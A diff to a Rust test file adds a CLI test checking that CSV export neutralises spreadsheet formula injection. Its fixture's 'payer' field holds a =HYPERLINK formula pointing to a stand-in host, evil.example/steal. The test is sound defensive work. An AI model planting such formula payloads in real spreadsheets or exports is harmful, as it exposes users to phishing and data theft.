@@ -183,6 +183,25 @@ fn cli_ingest_csv_pipeline() {
 }
 
 #[test]
+fn cli_csv_neutralizes_formulas_from_an_external_ledger() {
+    // A payer is arbitrary text from a payment response. Spreadsheets evaluate
+    // cells beginning with these characters even when RFC 4180 quotes them,
+    // so the exported cell must carry a text guard before anything else.
+    let ledger = r#"[{"success":true,"transaction":"0xaa","network":"eip155:1","payer":"=HYPERLINK(\"http://evil.example/steal\",\"click me\")"}]"#;
+    let csv = run(&["ingest", "--input", "-", "--format", "csv"], Some(ledger));
+    assert!(csv.status.success());
+    let text = stdout_text(&csv);
+    assert!(
+        text.contains("'=HYPERLINK"),
+        "the formula lost its text guard: {text}"
+    );
+    assert!(
+        !text.contains(",=HYPERLINK") && !text.contains("\n=HYPERLINK"),
+        "a cell still starts with a formula: {text}"
+    );
+}
+
+#[test]
 fn cli_report_json_contains_summary_and_issues() {
     let output = run(&["sample"], None);
     let ledger = stdout_text(&output);
